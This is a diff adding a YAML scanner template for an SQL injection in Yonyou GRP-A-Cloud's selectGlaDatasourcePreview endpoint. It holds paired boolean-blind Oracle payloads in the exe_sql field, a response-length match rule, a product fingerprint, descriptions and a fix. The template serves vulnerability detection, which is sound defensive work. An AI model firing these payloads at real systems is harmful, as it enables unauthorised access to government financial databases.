@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0299
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /gla/dataSource/selectGlaDatasourcePreview
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: exe_sql=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||CHR(113)||CHR(122)||CHR(107)||CHR(106)||CHR(113)||(SELECT (CASE WHEN (2867=2867) THEN 1 ELSE 0 END) FROM DUAL)||CHR(113)||CHR(98)||CHR(118)||CHR(107)||CHR(113)||CHR(62))) FROM DUAL)&pageNumber=1&pageSize=10&exe_param=11,1,11,1,11,1
+    AdditionalParams: ""
+    Remark: 第一步（真条件）：语料原始载荷（含恒真条件，如 1=1）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /gla/dataSource/selectGlaDatasourcePreview
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: exe_sql=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||CHR(113)||CHR(122)||CHR(107)||CHR(106)||CHR(113)||(SELECT (CASE WHEN (2867=1) THEN 1 ELSE 0 END) FROM DUAL)||CHR(113)||CHR(98)||CHR(118)||CHR(107)||CHR(113)||CHR(62))) FROM DUAL)&pageNumber=1&pageSize=10&exe_param=11,1,11,1,11,1
+    AdditionalParams: ""
+    Remark: 第二步（假条件）：把恒真条件机械改造成恒假条件（如 1=1→1=2）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: expr
+    ResponseIndex: 1
+    Target: body
+    Condition: ""
+    Content: abs(sub(len(GetRespBody(0)), len(GetRespBody(1)))) > 20
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - info-leak
+  - csrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友GRP-A-Cloud政府财务云系统接口selectGlaDatasourcePreview存在SQL注入漏洞
+    Description: |-
+      用友政务软件有限公司由用友（集团）和中国财政科学研究院共同设立，是面向政府部门、事业单位、非营利组织的全方位业务管理信息化解决方案提供商，是中国电子政务百强企业、中国领先的公共财政管理软件提供商、中国领先的行政事业单位计划财务管理软件提供商。公司的业务涵盖财政、银行、税务、社保、民生、公安、交通、海关、国土资源等行业。用友GRP A++Cloud政府财务云exe_sql存在SQL注入漏洞，攻击者可通过该漏洞获取数据库敏感信息。
+      【判定依据（布尔盲注）】第二步把载荷里的恒真条件改造成恒假条件（如 `1=1`→`1=2`），两次响应体长度差超过 20 字节即判定——真假条件的差异只体现在页面内容上，长度差是最稳的信号。
+      页面含随机内容（时间戳/广告/CSRF token）时长度天然抖动，会误报；阈值不宜过小；建议人工复核命中证据里的两次响应。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限。
+    AffectedProducts: 指纹：body="/pf/portal/login/css/fonts/style.css"
+  en:
+    Name: Yonyou GRP-A-Cloud Government Financial Cloud System selectGlaDatasourcePreview SQL Injection Vulnerability
+    Description: |-
+      Yonyou Government Software Co., Ltd. was jointly established by Yonyou (Group) and the Chinese Academy of Fiscal Sciences; it is a provider of comprehensive business management informatization solutions for government departments, public institutions, and non-profit organizations, a top-100 Chinese e-government enterprise, China's leading public finance management software provider, and China's leading financial planning and management software provider for administrative and public institutions. The company's business covers finance, banking, taxation, social security, livelihood, public security, transportation, customs, land and resources, and other industries. The Yonyou GRP A++Cloud government financial cloud exe_sql has a SQL injection vulnerability, through which attackers can obtain sensitive database information.
+      [Judgment basis (boolean blind)] The second step turns the always-true condition in the payload into an always-false one (e.g., `1=1`→`1=2`); it is judged when the difference between the two response body lengths exceeds 20 bytes — the difference between true and false conditions only shows up in page content, and the length difference is the most stable signal.
+      When the page contains random content (timestamps/ads/CSRF tokens), the length naturally fluctuates and causes false positives; the threshold should not be too small; it is recommended to manually review the two responses in the hit evidence.
+    Solution: Use parameterized queries/prepared statements; validate input by type and whitelist; grant database accounts least privilege.
+    AffectedProducts: 'Fingerprint: body="/pf/portal/login/css/fonts/style.css"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
